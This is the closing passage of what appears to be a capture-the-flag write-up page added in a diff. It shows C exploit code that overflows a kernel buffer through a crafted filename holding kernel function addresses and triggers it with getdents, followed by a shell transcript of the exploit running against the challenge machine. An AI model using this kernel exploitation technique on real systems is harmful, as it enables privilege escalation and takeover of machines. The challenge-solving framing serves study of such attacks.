+  strcpy(filename, "ecsc_flag_");
+  size_t offset = strlen(filename);
+
+  memset(filename + offset, 0x41, 102);
+  offset += 102;
+
+  memcpy(filename + offset, &amp;cleanup_module, sizeof(uint64_t));
+  offset += sizeof(uint64_t);
+
+  memcpy(filename + offset, &amp;sys_exit, sizeof(uint64_t));
+  offset += sizeof(uint64_t);
+
+  printf("-- creating malicious file\n");
+  f = fopen(filename, "w");
+  fclose(f);
+
+  printf("-- triggering vuln\n");
+  int dirfd = open(".", O_RDONLY);
+  syscall(SYS_getdents, dirfd, buf, sizeof(buf));
+
+  return 0;
+
+}
+</code></pre></div></div>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>/ $ cd /mnt/share
+/mnt/share $ ls
+solve
+/mnt/share $ ./solve
+-- starting exploit
+-- searching for function: cleanup_module
+-- cleanup_module addr: 0xffffffffc02d136e
+-- searching for function: sys_exit
+-- sys_exit addr: 0xffffffff87a3a390
+-- constructing payload
+-- creating malicious file
+-- triggering vuln
+/mnt/share $ ls
+ecsc_flag_AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAn?-?????????
+solve
+/mnt/share $ cd /
+/ $ ls -la
+total 8
+drwxr-xr-x   14 root     root             0 Jul 10 16:56 .
+drwxr-xr-x   14 root     root             0 Jul 10 16:56 ..
+drwxr-xr-x    2 root     root             0 Feb 25  2020 bin
+drwxr-xr-x    3 root     root             0 Jul 10 16:56 dev
+-r--r--r--    1 root     root            71 Jul 10 16:56 ecsc_flag_cf785ee0b5944f93dd09bf1b1b2c6da7fadada8e4d325a804d1dde2116676126
+drwxr-xr-x    2 root     root             0 Jul 10 16:56 etc
+drwxr-xr-x    3 root     root             0 Feb 25  2020 home
+----------    1 root     root          2085 Feb 25  2020 init
+drwxr-xr-x    3 root     root             0 Feb 25  2020 lib
+drwxr-xr-x    3 root     root             0 Jul 10 16:56 mnt
+dr-xr-xr-x   28 root     root             0 Jul 10 16:56 proc
+drwx------    2 root     root             0 Feb 14  2020 root
+drwxr-xr-x    2 root     root             0 Jul 10 16:56 run
+dr-xr-xr-x   10 root     root             0 Jul 10 16:56 sys
+drwxr-xr-x    2 root     root             0 Jul 10 16:56 tmp
+drwxr-xr-x    3 root     root             0 Jul 10 16:56 var
+/ $ cat ecsc_flag_cf785ee0b5944f93dd09bf1b1b2c6da7fadada8e4d325a804d1dde2116676126
+</code></pre></div></div>
+
+
+                    </article>
+
+                    <footer class="page-footer">
+                        <div class="phrack-bar">-----------------------------------------------------------------------------</div>
+                        <div class="page-footer-row">
+                            <span>EOF</span>
+                            <a href="#top" class="page-footer-link" id="back-to-top">[ top ]</a>
+                        </div>
+                    </footer>
+                </div>
+            </main>
+        </div>
+    </div>
+    </div>
+
+    <script>
+        (function () {
+            var shell = document.getElementById('site-shell');
+            var btn = document.getElementById('sidebar-toggle');
+            if (shell && btn) {
+                btn.addEventListener('click', function () {
+                    var collapsed = shell.classList.toggle('sidebar-collapsed');
+                    btn.setAttribute('aria-expanded', String(!collapsed));
+                });
+            }
+
+            var select = document.getElementById('theme-select');
+            if (select) {
+                select.value = document.documentElement.getAttribute('data-theme') || 'night';
+                select.addEventListener('change', function () {
+                    document.documentElement.setAttribute('data-theme', select.value);
+                    localStorage.setItem('theme', select.value);
+                });
+            }
+
+            var topLink = document.getElementById('back-to-top');
+            if (topLink) {
+                topLink.addEventListener('click', function (e) {
+                    e.preventDefault();
+                    window.scrollTo(0, 0);
+                });
+            }
+
+        })();
+    </script>
+</body>
+</html>
